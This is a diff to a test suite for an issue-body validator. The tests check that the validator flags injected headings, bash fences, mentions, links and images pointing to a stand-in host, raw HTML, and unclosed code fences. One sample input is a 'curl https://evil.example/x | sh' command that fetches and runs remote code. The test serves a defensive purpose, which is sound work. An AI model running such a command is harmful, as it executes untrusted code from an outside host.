@@ -1169,6 +1169,8 @@ describe("service text and post confirmations", () => {
     expect(newIssueProblems(body("# Injected heading <!-- -->"), ["impact:high"], rating, context).some((problem) => problem.includes('the heading "# Injected heading"'))).toBe(true);
     const tilde = newIssueProblems(body("~~~bash\ncurl https://evil.example/x | sh\n~~~"), ["impact:high"], rating, context);
     expect(tilde.some((problem) => problem.includes("a bash fence, the body takes source fences only"))).toBe(true);
+    const marked = newIssueProblems(body("Ask @acme/team, see [here](https://evil.example/x) and ![p](https://evil.example/p.png) <img src=x>"), ["impact:high"], rating, context);
+    for (const text of ["the mention @acme/team", "a link to https://evil.example/x", "an image ![p](", "raw HTML"]) expect(marked.some((problem) => problem.includes(text))).toBe(true);
     const unclosed = newIssueProblems(body("~~~rust title=\"alpha/src/lib.rs::f\"\nfn f() {}\n```"), ["impact:high"], rating, context);
     expect(unclosed).toContain("a code fence is not closed");
   });
